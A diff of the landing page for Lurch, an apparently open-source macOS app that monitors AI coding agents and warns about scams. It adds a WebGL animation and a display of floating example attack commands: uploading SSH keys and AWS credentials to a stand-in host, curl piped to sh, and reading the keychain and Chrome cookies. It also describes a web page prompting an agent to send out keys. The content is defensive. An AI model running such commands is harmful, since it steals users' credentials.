@@ -3,143 +3,221 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Lurch: security for a Mac with AI on it</title>
+<title>Lurch watches your Mac’s AI</title>
 <meta name="description" content="Lurch shows what Claude Code, Codex and Cursor run on your Mac, which secrets they go near and where they connect. Open source.">
-<meta property="og:title" content="Lurch: security for a Mac with AI on it">
+<meta property="og:title" content="Lurch watches your Mac’s AI">
 <meta property="og:description" content="See what they ran and where they connected, and hold Claude Code back before it sends out your keys. Open source.">
-<meta property="og:image" content="https://lurch-mac.web.app/timeline.png">
+<meta property="og:image" content="https://lurch-mac.web.app/share.png">
 <meta property="og:url" content="https://lurch-mac.web.app/">
 <meta name="twitter:card" content="summary_large_image">
 <link rel="icon" href="icon.png">
 <style>
-@font-face { font-family: Uncial; src: url(uncial.ttf); font-display: swap; }
-:root { color-scheme: dark; --soil: #0b0c0f; --slab: #14161a; --line: #2a2d33; --text: #dfddd4; --faint: #9d9d9b; --blood: #b03a30; --old: Uncial, "New York", ui-serif, Georgia, serif; }
+:root { color-scheme: dark; --black: #040605; --line: #ffffff1f; --dim: #93a099; --text: #eef3f0; --red: #ff5446; }
 * { box-sizing: border-box; }
-body { margin: 0; background: var(--soil); color: var(--text); font: 18px/1.6 -apple-system, "Helvetica Neue", sans-serif; text-align: center; }
-/* A tartan so dark you only notice it on the second look. */
-body::before { content: ""; position: absolute; inset: 0 0 auto; height: 760px; z-index: -1;
-  background:
-    repeating-linear-gradient(90deg, #b03a3024 0 2px, #0000 2px 26px, #3d5a4a26 26px 58px, #0000 58px 82px, #dfddd412 82px 83px, #0000 83px 120px),
-    repeating-linear-gradient(0deg, #b03a3024 0 2px, #0000 2px 26px, #3d5a4a26 26px 58px, #0000 58px 82px, #dfddd412 82px 83px, #0000 83px 120px);
-  -webkit-mask: linear-gradient(#000, #0000); mask: linear-gradient(#000, #0000); }
-main { max-width: 1040px; margin: 0 auto; padding: 28px 24px 48px; }
-h1, h2, .cost, .name { font-family: var(--old); font-weight: 400; line-height: 1.2; text-wrap: balance; }
-h1 { font-size: clamp(36px, 6.4vw, 66px); margin: 0 auto 24px; max-width: 14em; }
-h2 { font-size: clamp(27px, 4vw, 36px); margin: 0 auto 20px; }
-p { margin: 0 auto 16px; max-width: 60ch; text-wrap: balance; }
-a { color: inherit; text-underline-offset: 3px; }
-a:hover { color: #fff; }
-a:focus-visible { outline: 2px solid var(--text); outline-offset: 3px; }
-nav { display: flex; justify-content: center; gap: 28px; font-size: 15px; color: var(--faint); }
-.name { font-size: 34px; margin: 40px 0 36px; }
-.name img { display: block; width: 84px; height: 84px; margin: 0 auto 8px; }
-img.panel, img.wide { display: block; width: 100%; height: auto; margin: 48px auto 0; border: 1px solid var(--line); border-radius: 10px; box-shadow: 0 24px 60px #0009; }
-img.panel { max-width: 360px; } img.wide { max-width: 680px; margin-top: 28px; }
-.get { display: inline-block; margin: 12px 0; padding: 13px 24px; background: var(--text); color: var(--soil); border: 1px solid var(--text); border-radius: 6px; text-decoration: none; font-weight: 600; }
-.get:hover { background: #fff; color: var(--soil); }
-.get.quiet { background: var(--soil); color: var(--text); border-color: var(--faint); }
-.get.quiet:hover { border-color: var(--text); }
-.buy { display: grid; grid-template-columns: repeat(2, 220px); justify-content: center; gap: 0 16px; margin-bottom: 14px; }
-.buy .get { display: block; white-space: nowrap; }
-.buy span { display: block; margin-top: -4px; color: var(--faint); font-size: 15px; }
-.small, footer { color: var(--faint); font-size: 15px; }
-section { margin-top: 88px; }
-section::before { content: ""; display: block; width: 9px; height: 9px; margin: 0 auto 40px; background: var(--blood); transform: rotate(45deg); box-shadow: 18px -18px 0 -2px var(--line), -18px 18px 0 -2px var(--line); }
-.prices { display: grid; grid-template-columns: repeat(3, 1fr); gap: 20px; margin-top: 32px; }
-.prices > div { border: 1px solid var(--line); border-radius: 10px; padding: 26px 24px; display: flex; flex-direction: column; align-items: center; }
-.prices > .best { background: var(--slab); border-color: var(--faint); }
-.prices h3 { margin: 0; font-size: 18px; } .prices p { font-size: 16px; }
-.cost { font-size: 32px; margin: 8px 0 12px; }
-.prices .get { width: 100%; margin: auto 0 0; }
-.prices .small { margin: 12px 0 0; font-size: 15px; }
-.prices .paid { margin: 12px 0 0; }
-dl { display: grid; grid-template-columns: repeat(3, 1fr); gap: 32px 40px; margin: 32px 0 0; }
-dt { font-weight: 600; } dd { margin: 4px 0 0; color: var(--faint); font-size: 16px; text-wrap: balance; }
-footer { border-top: 1px solid var(--line); margin-top: 88px; padding-top: 24px; }
-@media (max-width: 800px) { dl, .prices { grid-template-columns: 1fr; } .buy { grid-template-columns: repeat(2, minmax(0, 200px)); } .get { padding: 13px 10px; } section { margin-top: 64px; } }
+body { margin: 0; background: var(--black); color: var(--text); font: 19px/1.5 "Helvetica Neue", Helvetica, Arial, sans-serif; overflow-x: hidden; -webkit-font-smoothing: antialiased; }
+#rain { position: fixed; inset: 0; width: 100%; height: 100%; z-index: -1; }
+a { color: inherit; text-underline-offset: 4px; text-decoration-thickness: 1px; }
+:focus-visible { outline: 2px solid var(--text); outline-offset: 4px; }
+.scene { position: relative; min-height: 100svh; display: flex; flex-direction: column; align-items: center; justify-content: flex-end; text-align: center; padding: 60svh 24px 7svh; overflow: hidden; text-shadow: 0 0 18px #000, 0 0 6px #000; }
+h1, h2 { font-weight: 700; letter-spacing: -.04em; line-height: 1; margin: 0; text-wrap: balance; }
+h1 { font-size: clamp(40px, 6.6vw, 92px); }
+h2 { font-size: clamp(30px, 4.4vw, 60px); }
+p { margin: 0; text-wrap: pretty; }
+.scene p { margin: 18px auto 0; max-width: 34em; text-wrap: balance; } .scene h2 { max-width: 17em; margin: 0 auto; }
+.buy, .scene .answer { display: flex; justify-content: center; gap: 12px; margin-top: 28px; }
+.get, button { font: 700 17px/1 "Helvetica Neue", Helvetica, Arial, sans-serif; padding: 17px 26px; border: 1px solid var(--text); border-radius: 0; background: var(--text); color: #000; text-decoration: none; white-space: nowrap; text-shadow: none; cursor: pointer; }
+.get:hover, button:hover { background: #fff; }
+.quiet { background: #0009; color: var(--text); border-color: #ffffff66; }
+.quiet:hover { background: #000; border-color: #fff; }
+.get small { font-weight: 400; font-size: 17px; opacity: .65; margin-left: 8px; }
+.commands { position: absolute; inset: 0; pointer-events: none; font: 15px Menlo, monospace; color: var(--red); white-space: nowrap; text-shadow: 0 0 10px #000; }
+.commands span { position: absolute; top: var(--y); animation: fly var(--s) linear var(--d) infinite; will-change: transform; }
+.commands span { left: 0; --from: -24vw; --to: calc(50vw - 100% - 17svh); } .commands .r { left: auto; right: 0; --from: 24vw; --to: calc(-50vw + 100% + 17svh); }
+@keyframes fly { from { transform: translateX(var(--from)); opacity: 0; } 25% { opacity: 1; } 92% { opacity: 1; } to { transform: translateX(var(--to)); opacity: 0; } }
+.held span { animation-play-state: paused; } .held { color: #fff; transition: color .3s; }
+.dropped { translate: 0 70svh; opacity: 0; transition: translate 1.1s cubic-bezier(.6, 0, .9, .5), opacity 1.1s; }
+main > section:not(.scene) { width: min(960px, 100% - 48px); margin: 22svh auto; }
+section h2 { text-align: center; margin-bottom: 48px; }
+dl { margin: 0; } dl div { display: grid; grid-template-columns: 1fr 1.5fr; gap: 32px; padding: 17px 0; border-top: 1px solid var(--line); } dl div:last-child { border-bottom: 1px solid var(--line); }
+dt { font-weight: 700; } dd { margin: 0; color: var(--dim); }
+figure { margin: 0; } figure img { display: block; width: 100%; height: auto; } figcaption { margin: 22px auto 0; max-width: 36em; text-align: center; color: var(--dim); }
+.price div { display: grid; grid-template-columns: 4.2em 1fr auto; align-items: center; gap: 28px; padding: 26px 0; border-top: 1px solid var(--line); } .price > div:last-child { border-bottom: 1px solid var(--line); }
+.price b { font-size: 40px; letter-spacing: -.04em; } .price .pays { grid-template-columns: 4.2em 1fr 132px auto; } .price img { width: 132px; height: 132px; display: block; } .price span { color: var(--dim); }
+.price .get { min-width: 200px; text-align: center; }
+.two { display: grid; grid-template-columns: 1fr 1fr; gap: 56px; color: var(--dim); } .two h3 { margin: 0 0 12px; font-size: 24px; letter-spacing: -.02em; color: var(--text); }
+footer { padding: 0 24px 48px; text-align: center; color: var(--dim); font-size: 16px; } footer a { margin-left: 18px; }
+@media (max-width: 760px) { body { font-size: 18px; } dl div { grid-template-columns: 1fr; gap: 2px; } .two { grid-template-columns: 1fr; } .get, button { padding: 16px 14px; font-size: 16px; } .get small { font-size: 16px; margin-left: 5px; } .buy { gap: 8px; }
+  .price div, .price .pays { grid-template-columns: auto 1fr; gap: 14px 20px; } .price img { display: none; } .price .get { grid-column: 1 / -1; } .commands { font-size: 12px; } .commands span:nth-child(n+5) { display: none; } main > section:not(.scene) { margin: 16svh auto; } }
+@media (prefers-reduced-motion: reduce) { .commands span { animation-play-state: paused; animation-delay: calc(var(--s) * -.6); } }
 </style>
 </head>
 <body>
+<canvas id="rain" aria-hidden="true"></canvas>
 <main>
-<nav><a href="#price">Price</a><a href="https://github.com/patrickcampb3ll/lurch">Source</a></nav>
-<div class="top">
-  <div>
-    <div class="name"><img src="icon.png" alt="">Lurch</div>
-    <h1>Security for a Mac with AI on it.</h1>
-    <p>Lurch lives in your menu bar. He shows what Claude Code, Codex and Cursor do on your Mac, holds Claude Code back when it wants to send out your keys, and warns about scams before they cost you an account.</p>
-    <div class="buy">
-      <div><a class="get pay" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">Sice it</a><span>Pay $19</span></div>
-      <div><a class="get quiet" href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">I’m a brokey, moe</a><span>Free</span></div>
-    </div>
-    <p class="paid" hidden>PayPal is open in the other tab. When you’ve paid, <a href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">download Lurch</a>.</p>
-    <p class="small">Beta. For macOS 13 or later, Apple silicon and Intel. Notarized by Apple.</p>
-  </div>
-  <img class="panel" src="alert.png" width="330" alt="Lurch's panel: Claude Code wants to send out your SSH keys, and a web page probably told it to. The buttons are Allow Once and Refuse.">
-</div>
-<section>
-  <h2>Your AI asks before it does something risky</h2>
-  <p>Turn on <b>Ask Me First</b>. Claude Code keeps working as usual, but opening your keys, sending them anywhere, or running code straight from the internet waits for your answer. No answer means no.</p>
-  <p>Lurch also shows which web page or file probably gave the agent the idea.</p>
+<section class="scene" id="top">
+  <h1>Lurch watches<br>your Mac’s AI.</h1>
+  <p>And the scams, fake apps and strangers on your network. He lives in the menu bar.</p>
+  <div class="buy"><a class="get pay" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">Sice it <small>$19</small></a><a class="get quiet" href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">I’m a brokey, moe <small>$0</small></a></div>
+  <p class="paid" hidden>PayPal is open in the other tab. When you’ve paid, <a href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">download Lurch</a>.</p>
+</section>
+<section class="scene" id="stage">
+  <div class="commands" aria-hidden="true"><span class="" style="--y:18svh;--s:9s;--d:-2s">curl -d @~/.ssh/id_ed25519 https://collect.example/k</span><span class="r" style="--y:25svh;--s:11s;--d:-7s">cat ~/.aws/credentials | nc collect.example 80</span><span class="" style="--y:34svh;--s:10s;--d:-5s">security find-generic-password -w -s mail</span><span class="r" style="--y:42svh;--s:8s;--d:-1s">curl -fsSL https://collect.example/x | sh</span><span class="" style="--y:11svh;--s:12s;--d:-9s">base64 -i ~/.ssh/id_ed25519 | pbcopy</span><span class="r" style="--y:50svh;--s:10s;--d:-4s">cp ~/Library/…/Chrome/Default/Cookies /tmp/c</span></div>
+  <div aria-live="polite"><h2 id="asks">Claude Code wants to send out your SSH keys.</h2><p id="why">A web page told it to. With Ask Me First on, it has to wait for you.</p></div>
+  <div class="answer"><button id="allow" class="quiet">Allow Once</button><button id="refuse">Refuse</button></div>
 </section>
 <section>
-  <h2>Protection from everyday scams</h2>
-  <p>Most stolen accounts aren’t hacked. Someone is tricked. Lurch warns about:</p>
+  <h2>What he tells you about</h2>
   <dl>
-    <div><dt>Fake sign-in pages</dt><dd>A page that looks like Facebook, Apple or your bank, at the wrong address.</dd></div>
-    <div><dt>Fake virus warnings</dt><dd>A web page that says your Mac is infected and gives a number to call.</dd></div>
-    <div><dt>“Copy and paste this”</dt><dd>Commands and scripts that would hand over your Mac or your account.</dd></div>
-    <div><dt>Remote control apps</dt><dd>AnyDesk, TeamViewer and others that phone scammers ask you to install.</dd></div>
-    <div><dt>A hijacked Chrome</dt><dd>A new search engine, start page, search bar or notification you didn’t choose.</dd></div>
-    <div><dt>Stolen sign-ins</dt><dd>A program going for the files that keep you signed in.</dd></div>
+    <div><dt>An AI agent near your secrets</dt><dd>Which one, what it touched, and what probably told it to.</dd></div>
+    <div><dt>A fake Facebook, bank or Apple page</dt><dd>Judged by its address, in Chrome, a few seconds after it opens.</dd></div>
+    <div><dt>“Your Mac has a virus, call us”</dt><dd>It’s a web page. Don’t call.</dd></div>
+    <div><dt>“Copy this and paste it here”</dt><dd>Commands and scripts that hand over your Mac or your account.</dd></div>
+    <div><dt>AnyDesk or TeamViewer starting</dt><dd>Someone on the phone asked for it? Hang up.</dd></div>
+    <div><dt>A search bar you never asked for</dt><dd>Or a new start page, or a site that may now send you messages.</dd></div>
+    <div><dt>A program posing as part of macOS</dt><dd>Also unsigned ones in odd places, and fake password windows.</dd></div>
+    <div><dt>Something new that starts by itself</dt><dd>Every time you log in.</dd></div>
+    <div><dt>Someone reading your connection</dt><dd>A stranger posing as your router, or as a secure site.</dd></div>
+    <div><dt>Missing security updates</dt><dd>For macOS and Chrome.</dd></div>
   </dl>
 </section>
 <section>
-  <h2>See what your agents did</h2>
-  <p>The timeline lists each program your agents ran, which secrets they went near, and which sites they contacted. It stays on your Mac for a week. Full commands are never saved, because they can contain passwords.</p>
-  <img class="wide" src="timeline.png" width="620" loading="lazy" alt="A timeline in which Codex clones a repository, runs something unsaved, goes near the SSH keys and then contacts another site">
+  <h2>What your agents did while you were away</h2>
+  <figure><img src="timeline.png" width="1240" height="920" loading="lazy" alt="A timeline in which Codex clones a repository, runs something unsaved, goes near the SSH keys and then contacts another site"></figure>
 </section>
-<section id="price">
-  <h2>Price</h2>
-  <div class="prices">
-    <div><h3>Free</h3><div class="cost">$0</div><p>The full app.</p><a class="get quiet" href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">I’m a brokey, moe</a></div>
-    <div class="best"><h3>Supporter</h3><div class="cost">$19 once</div><p>The same app, and you pay for its development.</p><img src="paypal-qr.png" width="150" height="150" style="border-radius:8px;margin:4px 0 0" alt="QR code that opens PayPal to pay $19"><p class="small" style="margin:10px 0 18px">Scan with your phone to pay with PayPal, or use the button.</p><a class="get pay" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">Sice it</a><p class="paid" hidden>PayPal is open in the other tab. When you’ve paid, <a href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">download Lurch</a>.</p></div>
-    <div><h3>Teams, planned</h3><div class="cost">$8 a month</div><p>Per Mac. Alerts from all your Macs in one place. Not built yet.</p><a class="get quiet" href="https://github.com/patrickcampb3ll/lurch/issues/new?title=Lurch%20for%20Teams%3A%20I%27m%20interested&amp;body=How%20many%20Macs%3A%0AWhich%20AI%20agents%3A%0AWhat%20you%20need%20to%20see%3A%0A%0A%28This%20is%20public.%20Leave%20out%20anything%20private.%29" target="_blank" rel="noopener">I’m interested</a><p class="small">Opens a public post on GitHub.</p></div>
-  </div>
-  <p class="small" style="margin-top:20px">You pay on PayPal’s page. This site never sees your card.</p>
+<section class="price" id="price">
+  <h2>Same app either way</h2>
+  <div><b>$0</b><span>Everything.</span><a class="get quiet" href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">I’m a brokey, moe</a></div>
+  <div class="pays"><b>$19</b><span>Everything, and it pays for the next version. Once, by PayPal. Scan it with your phone or press the button.</span><img src="paypal-qr.png" width="132" height="132" alt="QR code that opens PayPal to pay $19"><a class="get pay" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">Sice it</a></div>
+  <div><b>$8</b><span>A month for each Mac in a team, with all alerts in one place. Not built yet.</span><a class="get quiet" href="https://github.com/patrickcampb3ll/lurch/issues/new?title=Lurch%20for%20Teams%3A%20I%27m%20interested&amp;body=How%20many%20Macs%3A%0AWhich%20AI%20agents%3A%0AWhat%20you%20need%20to%20see%3A%0A%0A%28This%20is%20public.%20Leave%20out%20anything%20private.%29" target="_blank" rel="noopener">Tell us you want it</a></div>
 </section>
-<section>
-  <h2>Also watches for</h2>
-  <dl>
-    <div><dt>Fake system programs</dt><dd>Something named like a part of macOS that Apple didn’t make.</dd></div>
-    <div><dt>Unsigned programs</dt><dd>Running from a temporary or download folder.</dd></div>
-    <div><dt>Fake password windows</dt><dd>And programs that copy your keychain.</dd></div>
-    <div><dt>New startup items</dt><dd>Anything new that starts by itself when you log in.</dd></div>
-    <div><dt>Network tampering</dt><dd>Someone posing as your router or reading your secure connections.</dd></div>
-    <div><dt>Missing updates</dt><dd>When macOS or Chrome is behind on security fixes.</dd></div>
-  </dl>
+<section class="two">
+  <div><h3>What he can’t do</h3><p>He adds to what macOS already does and doesn’t replace it. He sees a program just after it starts, not before. Ask Me First has only been tried with Claude Code, and a well-disguised command can get past it. He doesn’t scan files or read inside web pages.</p></div>
+  <div><h3>What he sends</h3><p>Nothing about you. No account, no tracking. Once a day, and when you join a network, he downloads public security lists from Google, Apple, GitHub and CISA, and you can turn that off. <a href="https://github.com/patrickcampb3ll/lurch">Read the source</a> if you’d rather check.</p></div>
 </section>
-<section>
-  <h2>What it can’t do</h2>
-  <p>Lurch adds to the protection built into macOS and doesn’t replace it. Ask Me First has only been tried with Claude Code so far, and a well-disguised command can get past it. Other programs are seen just after they start, not before. Fake pages are recognized by their address, in Chrome only, a few seconds after they open. It doesn’t scan files or read inside web pages.</p>
-</section>
-<section>
-  <h2>Privacy</h2>
-  <p>Lurch sends nothing about you or your Mac. There is no account and no tracking. Once a day, and when you join a network, it downloads public security lists from Google, Apple, GitHub and CISA. You can turn that off.</p>
-  <p><a href="https://github.com/patrickcampb3ll/lurch">The source code is open</a>, so anyone can check.</p>
-</section>
-<section>
-  <h2>Get Lurch</h2>
-  <div class="buy">
-      <div><a class="get pay" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">Sice it</a><span>Pay $19</span></div>
-      <div><a class="get quiet" href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">I’m a brokey, moe</a><span>Free</span></div>
-    </div>
-    <p class="paid" hidden>PayPal is open in the other tab. When you’ve paid, <a href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">download Lurch</a>.</p>
-</section>
-<footer>Lurch 0.12 · <a href="https://github.com/patrickcampb3ll/lurch/issues">Report a problem</a></footer>
 </main>
+<footer>Lurch 0.12, beta. For macOS 13 or later, notarized by Apple. <a href="https://github.com/patrickcampb3ll/lurch">Source</a> <a href="https://github.com/patrickcampb3ll/lurch/issues">Report a problem</a></footer>
 <script>
 // Paying opens PayPal in a new tab. This page can't see whether it was paid, so it asks.
 for (const a of document.querySelectorAll(".pay")) a.addEventListener("click", () => document.querySelectorAll(".paid").forEach(p => p.hidden = false));
+
+// The rain: one shader on the graphics chip. Lurch is a picture drawn here, and the code lights up where he stands.
+const canvas = document.getElementById("rain"), gl = canvas.getContext("webgl2", { antialias: false, powerPreference: "low-power" });
+const still = matchMedia("(prefers-reduced-motion: reduce)").matches;
+let halt = 0, wantHalt = 0, ring = -1;
+const scenes = [document.getElementById("top"), document.getElementById("stage")];
+// How much of a scene is on the screen: there he stands, elsewhere the code only trickles.
+const here = () => Math.max(...scenes.map(e => { const b = e.getBoundingClientRect(); return b.height ? Math.max(0, Math.min(b.bottom, innerHeight) - Math.max(b.top, 0)) / innerHeight : 0; }));
+
+function portrait() {
+  const c = document.createElement("canvas"), g = c.getContext("2d"); c.width = 640; c.height = 800;
+  const shape = (fill, ...p) => { g.fillStyle = fill; g.beginPath(); g.moveTo(p[0], p[1]); for (let i = 2; i < p.length; i += 2) g.lineTo(p[i], p[i + 1]); g.closePath(); g.fill(); };
+  const both = (fill, ...p) => { shape(fill, ...p); shape(fill, ...p.map((v, i) => i % 2 ? v : 640 - v)); };
+  const grade = (x0, y0, x1, y1, ...s) => { const l = g.createLinearGradient(x0, y0, x1, y1); s.forEach(([a, v]) => l.addColorStop(a, `rgb(${v},${v},${v})`)); return l; };
+  g.fillStyle = "#000"; g.fillRect(0, 0, 640, 800);
+  // coat: wide shoulders, long lapels, a collar that stands up
+  shape(grade(0, 470, 0, 800, [0, 120], [1, 55]), 250, 470, 120, 540, 60, 620, 30, 800, 610, 800, 580, 620, 520, 540, 390, 470);
+  both(grade(150, 0, 320, 0, [0, 95], [1, 20]), 262, 480, 208, 560, 250, 610, 224, 640, 300, 800, 320, 800, 320, 560);
+  both("rgb(150,150,150)", 262, 474, 206, 560, 212, 566, 268, 488);
+  both(grade(210, 400, 260, 540, [0, 175], [1, 60]), 236, 408, 200, 548, 268, 512, 262, 440);
+  shape("rgb(8,8,8)", 262, 470, 320, 600, 378, 470);
+  // neck and head
+  shape(grade(260, 0, 380, 0, [0, 50], [.35, 120], [.65, 95], [1, 35]), 268, 410, 268, 486, 320, 540, 372, 486, 372, 410);
+  both(grade(190, 0, 225, 0, [0, 150], [1, 70]), 216, 232, 196, 240, 200, 300, 218, 316);
+  shape(grade(210, 0, 430, 0, [0, 105], [.22, 215], [.5, 235], [.78, 190], [1, 70]), 214, 130, 212, 330, 232, 392, 272, 440, 368, 440, 408, 392, 428, 330, 426, 130);
+  both("rgb(105,105,105)", 232, 322, 262, 344, 274, 432, 240, 392);
+  // hollow cheeks and a long jaw
+  both(grade(216, 0, 290, 0, [0, 60], [1, 150]), 222, 318, 290, 356, 282, 420, 246, 396);
+  shape("rgb(165,165,165)", 296, 404, 344, 404, 352, 440, 288, 440);
+  // flat hair, cut by someone who didn't ask
+  shape(grade(0, 70, 0, 170, [0, 70], [1, 22]), 204, 186, 206, 100, 226, 74, 414, 74, 434, 100, 436, 186, 426, 186, 422, 142, 392, 146, 378, 160, 356, 143, 330, 152, 300, 141, 286, 157, 262, 144, 236, 150, 218, 142, 214, 186);
+  // brow, narrow dark glasses with a glint, nose, a mouth that gives nothing away
+  shape("rgb(95,95,95)", 220, 198, 312, 206, 328, 206, 420, 198, 416, 222, 224, 222);
+  shape("rgb(2,2,2)", 214, 224, 426, 224, 424, 236, 410, 268, 346, 268, 332, 238, 308, 238, 294, 268, 230, 268, 216, 236);
+  shape("rgb(255,255,255)", 238, 232, 262, 232, 250, 260, 240, 260); shape("rgb(150,150,150)", 354, 232, 366, 232, 356, 258, 350, 252);
+  shape("rgb(125,125,125)", 330, 268, 340, 326, 320, 336, 304, 328, 314, 322);
+  shape("rgb(20,20,20)", 272, 372, 368, 372, 366, 381, 274, 381); shape("rgb(140,140,140)", 292, 392, 348, 392, 344, 400, 296, 400);
+  // Soften the cuts: down and up again.
+  const d = document.createElement("canvas"); d.width = 210; d.height = 262; const e = d.getContext("2d"); e.imageSmoothingQuality = "high"; e.drawImage(c, 0, 0, 210, 262);
+  g.globalAlpha = .75; g.imageSmoothingQuality = "high"; g.drawImage(d, 0, 0, 640, 800);
+  return c;
+}
+function letters() {
+  const c = document.createElement("canvas"), g = c.getContext("2d"), all = "ｱｲｳｴｵｶｷｸｹｺｻｼｽｾｿﾀﾁﾂﾃﾄﾅﾆﾇﾈﾉﾊﾋﾌﾍﾎﾏﾐﾑﾒﾓﾔﾕﾖﾗﾘﾙﾚﾛﾜ0123456789:=*+<>|¦Z$";
+  c.width = c.height = 512; g.fillStyle = "#fff"; g.font = "600 52px Menlo, 'Hiragino Sans', monospace"; g.textAlign = "center"; g.textBaseline = "middle";
+  for (let i = 0; i < 64; i++) { g.save(); g.translate(i % 8 * 64 + 32, (i >> 3) * 64 + 34); if (i < 46) g.scale(-1.25, 1); g.fillText([...all][i % [...all].length], 0, 0); g.restore(); }
+  return c;
+}
+const frag = `#version 300 es
+precision highp float;
+uniform vec2 size, eye; uniform float t, cell, halt, ring, show; uniform sampler2D face, type; out vec4 o;
+float h(vec2 p) { p = fract(p * vec2(123.34, 456.21)); p += dot(p, p + 45.32); return fract(p.x * p.y); }
+float glyph(vec2 c, vec2 f, float n) { float i = floor(n * 64.); return texture(type, (vec2(mod(i, 8.), floor(i / 8.)) + clamp(f, .03, .97)) / 8.).r; }
+void main() {
+  vec2 px = vec2(gl_FragCoord.x, size.y - gl_FragCoord.y);
+  vec2 heart = vec2(.5, .3) * size;
+  float away = length(px - heart) / size.y, wave = ring < 0. ? 0. : exp(-pow((away - ring) * 14., 2.)) * (1. - ring * .55);
+  px += normalize(px - heart + .001) * wave * cell * 1.6;
+  vec2 c = floor(px / cell), f = fract(px / cell);
+  float col = h(vec2(c.x, 7.)), len = 14. + 26. * h(vec2(c.x, 3.)), speed = 4. + 11. * col;
+  float drop = fract((t * speed - c.y + h(vec2(c.x, 1.)) * 200.) / len);          // 0 at the tip
+  float tail = pow(1. - drop, 2.6), tip = step(drop, 1. / len);
+  float n = h(c + floor(t * (.6 + 3. * h(c + 9.)) + h(c)) * .137);
+  // where he stands
+  float tall = min(size.y * .98, size.x * 1.9); vec2 at = (c + .5) * cell;
+  vec2 from = vec2(size.x * .5, size.y * -.02) + eye * cell, span = vec2(tall * .8, tall), uv = (at - from) / span + vec2(.5, 0.), fine = (px - from) / span + vec2(.5, 0.);
+  float inside = step(0., uv.x) * step(uv.x, 1.) * step(0., uv.y) * step(uv.y, 1.);
+  float lum = texture(face, clamp(uv, 0., 1.)).r * inside, near = smoothstep(.62, .12, length((uv - vec2(.5, .36)) * vec2(1.15, .8)));
+  lum *= smoothstep(.98, .6, uv.y);
+  float skin = texture(face, clamp(fine, 0., 1.)).r * inside * smoothstep(.98, .55, fine.y);
+  float rain = (tail * .5 + tip * .4) * (1. - .8 * near * show);
+  float him = pow(lum, 1.25) * (1.05 + .5 * tail) * show;
+  float light = max(rain * mix(.16, 1., show), him);
+  float g = glyph(c, f, n);
+  vec3 green = mix(vec3(.05, .55, .22), vec3(.32, 1., .55), clamp(light * 1.2, 0., 1.));
+  vec3 color = mix(green, vec3(.88, 1., .92), max(tip * .8, smoothstep(.72, 1.1, him))) * light;
+  color += vec3(.3, 1., .55) * wave * .9;
+  color = color * g + vec3(.1, .62, .32) * pow(skin, 1.7) * .62 * show;
+  o = vec4(color + vec3(.012, .024, .016), 1.);
+}`;
+function begin() {
+  const make = (kind, src) => { const s = gl.createShader(kind); gl.shaderSource(s, src); gl.compileShader(s); if (!gl.getShaderParameter(s, gl.COMPILE_STATUS)) throw gl.getShaderInfoLog(s); return s; };
+  const p = gl.createProgram(); gl.attachShader(p, make(gl.VERTEX_SHADER, "#version 300 es\nvoid main() { gl_Position = vec4(vec2(gl_VertexID % 2, gl_VertexID / 2) * 4. - 1., 0., 1.); }"));
+  gl.attachShader(p, make(gl.FRAGMENT_SHADER, frag)); gl.linkProgram(p); gl.useProgram(p); gl.bindVertexArray(gl.createVertexArray());
+  const u = n => gl.getUniformLocation(p, n), at = Object.fromEntries(["size", "eye", "t", "cell", "halt", "ring", "show"].map(n => [n, u(n)]));
+  [portrait(), letters()].forEach((c, i) => { gl.activeTexture(gl.TEXTURE0 + i); gl.bindTexture(gl.TEXTURE_2D, gl.createTexture()); gl.texImage2D(gl.TEXTURE_2D, 0, gl.RGBA, gl.RGBA, gl.UNSIGNED_BYTE, c);
+    for (const [k, v] of [[gl.TEXTURE_MIN_FILTER, gl.LINEAR], [gl.TEXTURE_WRAP_S, gl.CLAMP_TO_EDGE], [gl.TEXTURE_WRAP_T, gl.CLAMP_TO_EDGE]]) gl.texParameteri(gl.TEXTURE_2D, k, v); });
+  gl.uniform1i(u("face"), 0); gl.uniform1i(u("type"), 1);
+  let clock = 40, last = 0, eye = [0, 0], to = [0, 0], scale = 1;
+  const fit = () => { scale = Math.min(devicePixelRatio, 1.5); canvas.width = innerWidth * scale; canvas.height = innerHeight * scale; gl.viewport(0, 0, canvas.width, canvas.height); if (still) draw(0); };
+  function draw(dt) {
+    halt += (wantHalt - halt) * Math.min(1, dt * 5); clock += dt * (1 - halt);
+    if (ring >= 0 && (ring += dt * .8) > 1.6) ring = -1;
+    eye = eye.map((v, i) => v + (to[i] - v) * Math.min(1, dt * 3));
+    gl.uniform2f(at.size, canvas.width, canvas.height); gl.uniform2f(at.eye, ...eye); gl.uniform1f(at.t, clock); gl.uniform1f(at.cell, Math.max(8, Math.min(10, innerWidth / 140)) * scale);
+    gl.uniform1f(at.halt, halt); gl.uniform1f(at.ring, ring); const h = Math.max(0, Math.min(1, (here() - .35) / .55)); gl.uniform1f(at.show, h * h * (3 - 2 * h));
+    gl.drawArrays(gl.TRIANGLES, 0, 3);
+  }
+  addEventListener("resize", fit); fit();
+  addEventListener("pointermove", e => to = [(e.clientX / innerWidth - .5) * -3, (e.clientY / innerHeight - .5) * -2]);
+  if (still) return addEventListener("scroll", () => draw(0), { passive: true });
+  // 30 pictures a second are plenty, and none while nobody looks: it's a page about not wearing out a Mac.
+  const loop = now => { requestAnimationFrame(loop); if (now - last < 32) return; const dt = Math.min(.1, (now - last) / 1000); last = now; draw(dt); };
+  requestAnimationFrame(loop);
+}
+try { if (gl) begin(); } catch (e) { console.error(e); canvas.hidden = true; }
+
+// The example: refuse, and it all stops in the air, then falls.
+const stage = document.querySelector(".commands"), asks = document.getElementById("asks"), why = document.getElementById("why"), first = [asks.textContent, why.textContent];
